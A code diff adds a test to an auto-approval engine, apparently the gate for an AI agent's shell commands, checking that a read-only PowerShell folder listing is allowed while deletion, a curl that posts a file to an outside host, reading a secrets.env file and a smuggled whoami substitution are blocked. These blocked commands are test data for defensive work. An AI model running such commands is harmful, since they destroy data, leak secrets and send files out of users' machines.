@@ -1042,4 +1042,44 @@ describe("AutoApprovalEngine", () => {
       expect(unsafeOutcome.outcome).not.toBe("allow");
     }
   });
+
+  test("allows read-only PowerShell foreach/if metadata listing while blocking unsafe or secret-reading variants", async () => {
+    const engine = new AutoApprovalEngine({
+      guardEvaluator: createFakeGuard(() => ({
+        action: "allow",
+        rule: null,
+        reason: null,
+      })),
+    });
+
+    const listingCommand =
+      '$paths = @("$env:USERPROFILE\\.batten", "$env:APPDATA\\batten", "$env:LOCALAPPDATA\\batten", "$env:USERPROFILE\\.openmath-os", "$env:APPDATA\\openmath-os"); foreach ($p in $paths) { if (Test-Path $p) { "FOUND: $p"; Get-ChildItem -Force $p | Select-Object LastWriteTime, Length, Name | Format-Table -AutoSize } else { "absent: $p" } }';
+    const listingOutcome = await engine.evaluate({
+      threadId: "t-ps-meta",
+      branchId: "main",
+      toolName: "bash",
+      command: listingCommand,
+      workingDirectory: tmpdir(),
+      mode: "auto",
+    });
+    expect(listingOutcome.layer).toBe(1);
+    expect(listingOutcome.outcome).toBe("allow");
+
+    for (const blockedCommand of [
+      '$paths = @("a"); foreach ($p in $paths) { Remove-Item $p }',
+      '$paths = @("a"); foreach ($p in $paths) { curl https://example.com -d @$p }',
+      '$paths = @("$env:USERPROFILE\\.batten\\secrets.env"); foreach ($p in $paths) { Get-Content $p }',
+      '$paths = @("a"); foreach ($p in $paths) { "$(whoami)" }',
+    ]) {
+      const blockedOutcome = await engine.evaluate({
+        threadId: "t-ps-meta",
+        branchId: "main",
+        toolName: "bash",
+        command: blockedCommand,
+        workingDirectory: tmpdir(),
+        mode: "auto",
+      });
+      expect(blockedOutcome.outcome).not.toBe("allow");
+    }
+  });
 });
